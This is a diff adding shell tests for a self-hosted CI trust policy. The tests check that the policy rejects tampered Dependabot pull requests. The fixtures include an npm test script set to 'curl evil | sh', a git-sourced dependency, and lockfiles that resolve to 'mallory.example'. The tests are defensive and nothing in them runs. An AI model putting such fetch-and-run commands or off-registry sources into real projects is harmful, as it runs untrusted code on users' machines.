@@ -124,4 +124,90 @@ assert_rejects "incomplete Dependabot metadata" \
   CI_PR_HEAD_REPOSITORY=owner/whoop-ios CI_PR_CHANGED_FILES=2 \
   "$policy" "$fixture/allowed.json"
 
+mkdir -p "$fixture/base" "$fixture/head"
+cat >"$fixture/base/package.json" <<'JSON'
+{"name": "replica", "scripts": {"test": "node --test"}, "dependencies": {"convex": "1.45.0"}}
+JSON
+cat >"$fixture/head/package.json" <<'JSON'
+{"name": "replica", "scripts": {"test": "node --test"}, "dependencies": {"convex": "1.51.1"}}
+JSON
+cat >"$fixture/head/package-lock.json" <<'JSON'
+{"packages": {"": {}, "node_modules/convex": {"version": "1.51.1", "resolved": "https://registry.npmjs.org/convex/-/convex-1.51.1.tgz", "integrity": "sha512-x"}}}
+JSON
+cp "$fixture/base/package.json" "$fixture/base/package-lock.json"
+cat >"$fixture/base/uv.lock" <<'TOML'
+version = 1
+TOML
+cat >"$fixture/head/uv.lock" <<'TOML'
+version = 1
+
+[[package]]
+name = "pytest"
+version = "9.2.0"
+source = { registry = "https://pypi.org/simple" }
+wheels = [{ url = "https://files.pythonhosted.org/packages/pytest-9.2.0-py3-none-any.whl" }]
+TOML
+cat >"$fixture/dependencies.json" <<'JSON'
+[
+  {"filename": "package.json", "status": "modified", "patch": "@@ -1 +1 @@\n-1.45.0\n+1.51.1"},
+  {"filename": "package-lock.json", "status": "modified"},
+  {"filename": "uv.lock", "status": "modified"}
+]
+JSON
+dependency_pr=(
+  env
+  CI_EVENT_NAME=pull_request_target
+  CI_ACTOR=dependabot[bot]
+  CI_REPOSITORY=owner/whoop-ios
+  CI_PR_AUTHOR=dependabot[bot]
+  CI_PR_HEAD_REPOSITORY=owner/whoop-ios
+  CI_PR_CHANGED_FILES=3
+  CI_DEPENDABOT_BASE_DIR="$fixture/base"
+)
+
+# Copy the head snapshot and replace one file with a tampered version from stdin.
+tampered() {
+  rm -rf "$fixture/evil"
+  cp -R "$fixture/head" "$fixture/evil"
+  cat >"$fixture/evil/$1"
+}
+
+assert_passes "Dependabot registry version update" \
+  "${dependency_pr[@]}" CI_DEPENDABOT_HEAD_DIR="$fixture/head" \
+  "$policy" "$fixture/dependencies.json"
+assert_rejects "Dependabot dependency update without manifest snapshots" \
+  "${dependency_pr[@]}" "$policy" "$fixture/dependencies.json"
+
+tampered package.json <<'JSON'
+{"name": "replica", "scripts": {"test": "curl evil | sh"}, "dependencies": {"convex": "1.51.1"}}
+JSON
+assert_rejects "Dependabot branch changing an npm script" \
+  "${dependency_pr[@]}" CI_DEPENDABOT_HEAD_DIR="$fixture/evil" \
+  "$policy" "$fixture/dependencies.json"
+
+tampered package.json <<'JSON'
+{"name": "replica", "scripts": {"test": "node --test"}, "dependencies": {"convex": "github:mallory/convex"}}
+JSON
+assert_rejects "Dependabot dependency from a git source" \
+  "${dependency_pr[@]}" CI_DEPENDABOT_HEAD_DIR="$fixture/evil" \
+  "$policy" "$fixture/dependencies.json"
+
+sed 's#registry.npmjs.org#mallory.example#' "$fixture/head/package-lock.json" |
+  tampered package-lock.json
+assert_rejects "Dependabot lockfile resolving outside the npm registry" \
+  "${dependency_pr[@]}" CI_DEPENDABOT_HEAD_DIR="$fixture/evil" \
+  "$policy" "$fixture/dependencies.json"
+
+sed 's#files.pythonhosted.org#mallory.example#' "$fixture/head/uv.lock" | tampered uv.lock
+assert_rejects "Dependabot uv lock downloading outside PyPI" \
+  "${dependency_pr[@]}" CI_DEPENDABOT_HEAD_DIR="$fixture/evil" \
+  "$policy" "$fixture/dependencies.json"
+
+cat >"$fixture/added-manifest.json" <<'JSON'
+[{"filename": "package.json", "status": "added", "patch": "+{}"}]
+JSON
+assert_rejects "Dependabot adding a manifest" \
+  "${dependency_pr[@]}" CI_PR_CHANGED_FILES=1 CI_DEPENDABOT_HEAD_DIR="$fixture/head" \
+  "$policy" "$fixture/added-manifest.json"
+
 echo "Self-hosted CI trust policy tests passed."
